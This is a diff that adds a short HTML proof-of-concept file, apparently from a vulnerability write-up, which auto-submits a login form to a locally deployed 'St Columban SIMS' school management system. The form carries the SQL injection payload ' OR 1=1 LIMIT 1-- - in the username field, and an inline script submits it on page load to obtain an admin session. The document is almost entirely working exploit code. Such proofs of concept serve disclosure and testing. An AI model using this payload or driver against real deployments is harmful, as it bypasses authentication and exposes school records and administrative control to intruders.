@@ -1,0 +1,15 @@
+<!doctype html>
+<!--
+  F1 PoC driver: auto-submits the SQLi login form against a locally deployed
+  St Columban SIMS instance. Open in any browser; the form POSTs the payload,
+  the vulnerable login sets an admin session, and the app's own JS redirect
+  lands on the admin dashboard.
+-->
+<html><body>
+<form id="f" method="POST" action="http://localhost:8080/columbans/admin/login.php">
+  <input type="hidden" name="btnlogin" value="Login">
+  <input type="hidden" name="uname" value="' OR 1=1 LIMIT 1-- -">
+  <input type="hidden" name="pass" value="x">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body></html>
